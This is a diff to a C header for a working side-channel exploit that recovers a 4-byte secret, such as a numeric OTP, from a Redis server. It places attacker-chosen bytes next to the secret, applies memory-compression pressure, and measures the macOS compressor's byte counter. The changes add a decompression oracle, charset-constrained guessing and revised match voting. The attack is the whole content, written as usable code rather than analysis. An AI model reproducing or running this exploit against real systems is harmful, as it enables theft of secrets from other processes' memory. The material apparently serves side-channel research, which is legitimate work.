@@ -9,20 +9,16 @@
 #include <stdint.h>
 #include <sys/types.h>
 #include <unistd.h>
-#include <libproc.h>
-#include <sys/proc_info.h>
-
 #include <hiredis/hiredis.h>
 #include "wkdm/wkdm.h"
 #include "common.h"
 #include "pressure.h"
-#include "redis_layout.h"
 
 /* xzone bin-192 layout. */
 #define SLOTS_PER_CHUNK   73          /* 16384 / 224 bytes per slot */
 #define FILLER_VALUE_LEN  192         /* SDS value length = Redis bin class */
-/* Pre-spray size: enough to exhaust free slots so alloc_probe activates
- * a fresh chunk. Override via WKDM_PRE_SPRAY (default 2000 chunks). */
+/* Pre-spray budget for exhausting existing free slots in the 224-byte class.
+ * Override via WKDM_PRE_SPRAY (default 2000 chunks' worth of slots). */
 static inline int pre_spray_count(void) {
   const char *s = getenv("WKDM_PRE_SPRAY");
   return s ? atoi(s) : (2000 * SLOTS_PER_CHUNK);
@@ -114,6 +110,8 @@ static inline int redis_send_prefix_key(redisContext *rc, const char *key,
 #define ATTACK_CHURN_CORE_TAG_BASE 2
 /* Fraction of each worker region kept resident before cycling pages out. */
 #define ATTACK_CHURN_WINDOW_PCT 93
+/* Incompressible cold allocation (MB), compressed before measuring starts. */
+#define ATTACK_COLD_ALLOC_MB 768
 
 /* Vote lead required for classify_prefix decision. Margin 3 = need 4
  * match votes with 4-vote lead over nomatch; robust to single-sample noise. */
@@ -146,22 +144,15 @@ static inline int attack_delta_tol(void) {
   return env_get_int("WKDM_DELTA_TOL", 28, 0, 64);
 }
 
-static inline uint64_t attack_meas_timeout_ns(void) {
-  const char *s = getenv("WKDM_MEAS_TIMEOUT_MS");
-  uint64_t ms = s ? (uint64_t)strtoull(s, NULL, 0) : 500ULL;
-  if (ms == 0) ms = 1;
-  return ms * 1000000ULL;
-}
-#define ATTACK_MEAS_TIMEOUT_NS attack_meas_timeout_ns()
+#define ATTACK_CHARSET_MAX 256
 
 typedef struct {
   redisContext *rc;                    /* redis connection for SETRANGE delivery */
-  pid_t victim_pid;                    /* redis-server PID */
   const char *probe_key;               /* SDS key name for probe (for SETRANGE) */
-  uint64_t magazine_addr;              /* probe magazine start (4 MB region) */
-  int magazine_baseline_resident;      /* resident count before pressure evicts probe page */
-  int magazine_drop_min;               /* required resident-page drop to accept an event */
   int numeric_otp;                     /* if 1: secret is 4 ASCII digits; constrain Stage 1+2 */
+  uint8_t charset[ATTACK_CHARSET_MAX]; /* optional 4-byte secret alphabet, in search order */
+  int charset_len;
+  pressure_t *pressure;                /* churn workers, paused during decomp polls */
 } attack_ctx_t;
 
 /* Numeric-OTP optimization helpers. The 4-byte secret has each byte in
@@ -222,21 +213,6 @@ typedef struct {
   calibration_t calibration;
 } stage2_result_t;
 
-static inline int probe_page_compressed(const attack_ctx_t *ctx) {
-  int now = region_resident_pages(ctx->victim_pid, ctx->magazine_addr);
-  if (now < 0) return 0;
-  return (ctx->magazine_baseline_resident - now) >= ctx->magazine_drop_min;
-}
-
-static inline int probe_page_drop_from(const attack_ctx_t *ctx, int baseline_resident,
-                                       int drop_min, int floor_resident) {
-  int now = region_resident_pages(ctx->victim_pid, ctx->magazine_addr);
-  if (now < 0) return 0;
-  if ((baseline_resident - now) < drop_min) return 0;
-  if (floor_resident >= 0 && now > floor_resident) return 0;
-  return 1;
-}
-
 /* Build the fixed-width SETRANGE body used by both calibration and
  * classification: [zero pad | filler | payload]. Keeping the non-zero
  * words right-aligned preserves the same 4-packet group boundaries in
@@ -259,55 +235,103 @@ static inline void build_oracle_send_buf(uint32_t *send_buf,
   ((uint8_t *)send_buf)[0] = 0;
 }
 
-/* Send a prefix, wait for probe page to leave residency, return the
- * compressor-counter delta at that moment. Advances cb_prev on each
- * intervening non-probe compression so churn and probe events are
- * reported separately. Returns 0 on timeout. */
-static inline int64_t send_and_measure(const attack_ctx_t* ctx, const uint32_t* prefix,
-                                       int prefix_len, uint64_t timeout_ns) {
-  uint64_t cb_prev = get_compressed_bytes();
-  int warm_polls = env_get_int("WKDM_SEND_WARM_POLLS", 8, 0, 128);
-  int warm_sleep_us = env_get_int("WKDM_SEND_WARM_SLEEP_US", 1000, 0, 1000000);
-  int before = region_resident_pages(ctx->victim_pid, ctx->magazine_addr);
-  int warmed;
-  int call_drop_min;
-  int floor_resident = -1;
+/* =========================================================================
+ * Decompression oracle
+ * =========================================================================
+ * After each write, sleep WKDM_DECOMP_WAIT_MS for churn to compress the probe page, pause churn,
+ * fault the page back in with STRLEN on the probe key, and read the
+ * vm.compressor_bytes_used drop. TYPE + STRLEN on a warm key pre-fault everything
+ * except o->ptr, so the drop is the probe page's compressed size. */
 
-  if (before < 0) before = ctx->magazine_baseline_resident;
-  if (redis_send_prefix_key(ctx->rc, ctx->probe_key, prefix, (uint16_t)prefix_len) < 0) {
-    return 0;
-  }
-  warmed = before;
-  for (int i = 0; i < warm_polls; i++) {
-    int cur = region_resident_pages(ctx->victim_pid, ctx->magazine_addr);
-    if (cur > warmed) warmed = cur;
-    if (warm_sleep_us > 0 && i + 1 < warm_polls) usleep((useconds_t)warm_sleep_us);
-  }
+#define DECOMP_DROP_POLL_NS  (10000000ULL)  /* 10 ms */
+#define DECOMP_SETTLE_NS     (500000L)      /* 500 us quiet period after the last decrease */
+#define DECOMP_DRAIN_NS      (2000000L)     /* 2 ms */
+#define DECOMP_MAX_STEPS     3              /* more decreases per poll means a background fault burst */
+#define DECOMP_STABLE_NS     (500000ULL)    /* counter must hold this long before the snapshot */
+#define DECOMP_STABLE_MAX_NS (5000000ULL)   /* cap on the stability wait */
+#define DECOMP_WARM_KEY      "k:warm"   /* existing short string, created before low-page mode */
 
-  call_drop_min = ctx->magazine_drop_min > 0 ? ctx->magazine_drop_min : 1;
-  if (warmed > before) {
-    int warmed_delta = warmed - before;
-    if (warmed_delta > call_drop_min) call_drop_min = warmed_delta;
-    floor_resident = before;
-  }
+/* Fire-and-forget single-key command (TYPE: dict + robj, STRLEN: also o->ptr). */
+static inline int redis_append_touch(redisContext *rc, const char *cmd, const char *key) {
+  if (!g_redis_reply_off && redisAppendCommand(rc, "CLIENT REPLY SKIP") != REDIS_OK) return -1;
+  return redisAppendCommand(rc, "%s %s", cmd, key) == REDIS_OK ? 0 : -1;
+}
 
-  uint64_t deadline = now_ns() + timeout_ns;
-
-  while (now_ns() < deadline) {
-    uint64_t cb_now = get_compressed_bytes();
-    int64_t delta = (int64_t)(cb_now - cb_prev);
-    if (delta != 0) {
-      if (probe_page_drop_from(ctx,
-                               warmed > before ? warmed : ctx->magazine_baseline_resident,
-                               call_drop_min,
-                               floor_resident) == 1 ||
-          probe_page_compressed(ctx) == 1) {
-        return delta;
-      }
-      cb_prev = cb_now;
-    }
+static inline int redis_flush(redisContext *rc) {
+  int done = 0;
+  while (!done) {
+    if (redisBufferWrite(rc, &done) != REDIS_OK) return -1;
   }
   return 0;
+}
+
+/* Trigger a probe read and return the last bytes_used decrease (the probe page fault). */
+static inline int64_t poll_decomp_cumul(const attack_ctx_t *ctx) {
+  pressure_t *p = ctx->pressure;
+  pause_workers(p);
+  /* Pre-warm dictEntry, robj and the STRLEN path so only the probe SDS page faults in below. */
+  if (redis_append_touch(ctx->rc, "TYPE", ctx->probe_key) < 0 ||
+      redis_append_touch(ctx->rc, "STRLEN", DECOMP_WARM_KEY) < 0 || redis_flush(ctx->rc) < 0) {
+    resume_workers(p);
+    return INT64_MIN;
+  }
+  /* Format the trigger before the snapshot so no attacker heap page faults in the window. */
+  if (redis_append_touch(ctx->rc, "STRLEN", ctx->probe_key) < 0) {
+    resume_workers(p);
+    return INT64_MIN;
+  }
+  { struct timespec d = {0, DECOMP_DRAIN_NS}; nanosleep(&d, NULL); }
+
+  /* Wait for in-flight compressions and pre-warm faults to finish. */
+  uint64_t bused_before = get_compressor_bytes_used();
+  {
+    uint64_t t0 = now_ns(), t_change = t0;
+    while (now_ns() - t_change < DECOMP_STABLE_NS && now_ns() - t0 < DECOMP_STABLE_MAX_NS) {
+      uint64_t v = get_compressor_bytes_used();
+      if (v != bused_before) { bused_before = v; t_change = now_ns(); }
+    }
+  }
+  if (redis_flush(ctx->rc) < 0) {
+    resume_workers(p);
+    return INT64_MIN;
+  }
+
+  /* Track each counter step; the probe value is read last, so its fault is the last decrease. */
+  uint64_t prev = bused_before;
+  int64_t last_step = 0;
+  int n_steps = 0;
+  uint64_t t_last = 0;
+  uint64_t drop_end = now_ns() + DECOMP_DROP_POLL_NS;
+  for (;;) {
+    uint64_t t = now_ns();
+    if (t >= drop_end) break;
+    if (t_last && t - t_last >= (uint64_t)DECOMP_SETTLE_NS) break;
+    uint64_t v = get_compressor_bytes_used();
+    if (v == prev) continue;
+    if (v < prev) {
+      last_step = (int64_t)(prev - v);
+      n_steps++;
+      t_last = t;
+    }
+    prev = v;
+  }
+
+  resume_workers(p);
+  if (getenv("WKDM_VERBOSE"))
+    fprintf(stderr, "[verbose] decomp steps=%d cumul=%lld\n", n_steps,
+            (long long)(int64_t)(bused_before - prev));
+  return n_steps > DECOMP_MAX_STEPS ? 0 : last_step;
+}
+
+/* Send a prefix, wait for compression, and return the decompression drop. */
+static inline int64_t send_and_measure(const attack_ctx_t *ctx, const uint32_t *prefix,
+                                       int prefix_len) {
+  int wait_ms = env_get_int("WKDM_DECOMP_WAIT_MS", 120, 1, 5000);
+  if (redis_send_prefix_key(ctx->rc, ctx->probe_key, prefix, (uint16_t)prefix_len) < 0) return 0;
+  usleep((useconds_t)wait_ms * 1000u);
+  int64_t d = poll_decomp_cumul(ctx);
+  if (getenv("WKDM_VERBOSE")) fprintf(stderr, "[verbose] decomp drop=%lld\n", (long long)d);
+  return d == INT64_MIN ? 0 : d;
 }
 
 static inline int classify_delta_vote(int64_t d, int match_delta, int nomatch_delta, int tol) {
@@ -339,7 +363,7 @@ static inline int classify_prefix_count(const attack_ctx_t* ctx, const uint32_t*
   int valid = 0;
   int max_attempts = retries * 4;
   for (int r = 0; r < max_attempts && valid < retries; r++) {
-    int64_t d = send_and_measure(ctx, send_buf, ATTACK_SEND_LEN, ATTACK_MEAS_TIMEOUT_NS);
+    int64_t d = send_and_measure(ctx, send_buf, ATTACK_SEND_LEN);
     if (d <= 0 || d < floor || d > ceil) continue;  /* dirty/multi-batch */
     valid++;
     if (classify_delta_vote(d, match_delta, nomatch_delta, tol) == CLASSIFY_MATCH) {
@@ -378,7 +402,7 @@ static inline int classify_prefix(const attack_ctx_t* ctx, const uint32_t* fille
   int valid = 0;
   int max_attempts = retries * 4;
   for (int r = 0; r < max_attempts && valid < retries; r++) {
-    int64_t d = send_and_measure(ctx, send_buf, ATTACK_SEND_LEN, ATTACK_MEAS_TIMEOUT_NS);
+    int64_t d = send_and_measure(ctx, send_buf, ATTACK_SEND_LEN);
     if (d <= 0 || d < floor || d > ceil) continue;  /* dirty/multi-batch event */
     valid++;
     if (collect_deltas && delta_count < log_limit) delta_samples[delta_count++] = d;
@@ -386,15 +410,13 @@ static inline int classify_prefix(const attack_ctx_t* ctx, const uint32_t* fille
     int vote = classify_delta_vote(d, match_delta, nomatch_delta, tol);
     if (vote == CLASSIFY_MATCH) match_votes++;
     else if (vote == CLASSIFY_NOMATCH) nomatch_votes++;
-
-    if (match_votes >= nomatch_votes + required_lead) {
-      result = CLASSIFY_MATCH;
-      break;
-    }
-    if (nomatch_votes >= match_votes + required_lead) {
-      result = CLASSIFY_NOMATCH;
-      break;
-    }
+    if (match_votes >= nomatch_votes + required_lead ||
+        nomatch_votes >= match_votes + required_lead) break;
+  }
+  if (match_votes > nomatch_votes) {
+    result = CLASSIFY_MATCH;
+  } else if (nomatch_votes > match_votes) {
+    result = CLASSIFY_NOMATCH;
   }
 
   if (collect_deltas) {
@@ -418,8 +440,8 @@ static inline int classify_prefix(const attack_ctx_t* ctx, const uint32_t* fille
 /* Stages */
 int stage1_calibration_probe(const attack_ctx_t* ctx, calibration_t* cal_out);
 int run_stage1(const attack_ctx_t* ctx, int retries, int decision_margin, uint32_t scan_lo_upper22,
-               uint32_t scan_hi_upper22, stage1_result_t* result);
+               uint32_t scan_hi_upper22, const calibration_t* cal_in, stage1_result_t* result);
 int run_stage2(const attack_ctx_t* ctx, int retries, int decision_margin, uint32_t recovered_upper,
-               int recovered_bit9, const calibration_t* shared_cal, stage2_result_t* result);
+               int recovered_bit9, stage2_result_t* result);
 
 #endif /* ATTACK_REDIS_ORACLE_H */
